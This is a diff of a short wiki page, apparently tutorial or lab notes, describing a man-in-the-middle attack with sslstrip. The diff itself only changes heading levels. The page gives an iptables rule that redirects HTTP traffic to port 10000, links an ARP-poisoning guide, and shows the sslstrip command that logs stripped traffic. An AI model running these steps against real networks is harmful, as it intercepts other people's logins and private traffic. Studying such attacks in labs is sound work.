@@ -4,7 +4,7 @@ https://tools.kali.org/information-gathering/sslstrip
 
 sslstrip can fail against [HSTS](https://en.wikipedia.org/wiki/HTTP_Strict_Transport_Security).
 
-## 1. modify iptables.
+#### 1. modify iptables.
 
 [iptables](https://wiki.archlinux.org/index.php/iptables) is used to configure the Linux firewall.
 
@@ -14,11 +14,11 @@ Set an inbound rule to forward TCP segments from port 80 (HTTP) to another port 
 iptables -t nat -A PREROUTING -p tcp --destination-port 80 -j REDIRECT -–to-port 10000
 ```
 
-## 2. Establish a MitM. 
+#### 2. Establish a MitM. 
 
 https://github.com/jennydaman/twlinux/wiki/Man-in-the-Middle-(MitM)-Attack-%E2%80%93-ARP-Poisoning
 
-## 3. Exploit using sslstrip
+#### 3. Exploit using sslstrip
 
 ```bash
 sslstrip -w sslstrip.log -l 10000
